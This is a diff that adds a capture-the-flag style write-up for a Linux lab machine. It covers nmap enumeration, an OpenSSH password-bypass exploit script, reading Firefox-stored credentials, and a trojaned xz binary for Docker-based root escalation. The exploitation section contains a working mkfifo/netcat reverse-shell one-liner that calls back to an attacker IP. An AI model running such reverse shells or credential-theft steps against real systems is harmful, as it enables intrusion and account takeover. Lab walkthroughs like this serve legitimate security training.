@@ -1,0 +1,63 @@
+# Profile
+- Lab: DoubleTake
+- ip: 10.129.8.3
+- Category: Linux
+
+# Enumeration
+sudo nmap -sC -sV -p- 10.129.8.3 -oN x2_nmap
+\-> 22/ssh, 80/http ==> Basic realm=Zentara ???
+
+```nmap
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.6 (protocol 2.0)
+80/tcp open  http    nginx 1.24.0 (Ubuntu)
+|_http-title: Site doesn't have a title (text/html; charset=utf-8).
+| http-auth: 
+| HTTP/1.1 401 UNAUTHORIZED\x0D
+|_  Basic realm=Zentara
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+```
+
+ssh OpenSSH 10.6 --> CVE-2026-123158 --> Password Authentication bypass
+
+- As alpine
+    We look around and we find ~/.mozilla/firefox/zentara.default/logins.json which contains the credentials encrypted in base64. --> bob:CorrectHorseBatteryStaple
+
+- As bob
+    Exploring the web application Zentara, we discover we have Docker 29.5.0 and API for deploy archived compressions, this correspond to CVE-2026-41567.
+    
+# Exploitation
+- Check the users vulnerable to exploit
+  `python3 exploit.py --single 10.129.8.3 --port 22 --auto`
+
+- Use the available vulnerable user to launch the attack and gain a reverse shell
+```bash
+# Terminal 1
+python3 exploit.py --single 10.129.8.3 --port 22 --user alpine --cmd 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.17.72 7777 >/tmp/f'
+
+# Terminal 2
+nc -lvnp 7777
+```
+    And we get a foothold as alpine.
+
+Using the credentials we got from alpine enumeration, we get a foothold as bob. We also got Web access to the web application Zentara.
+
+- Exploiting the CVE-2026-41567
+
+- We build the trojan xz ( which will be used to remplace the /usr/bin/xz of the container and thus as the deployment has root priv, it will ge given to the trojan and later it will be give access deserving of trojan )
+
+- We deploy, trojan xz, and then trigger all it by another decoy deployment just to trigger all it.
+
+
+- We got root access.
+
+
+
+# Links
+https://nvd.nist.gov/vuln/detail/cve-2026-123158
+https://app.opencve.io/cve/CVE-2026-123158
+https://github.com/gabrielunknown/CVE-2026-123158_SSHole/blob/main/exploit.py
+https://github.com/advisories/GHSA-x86f-5xw2-fm2r
+https://nvd.nist.gov/vuln/detail/cve-2026-41567
+https://app.opencve.io/cve/CVE-2026-41567
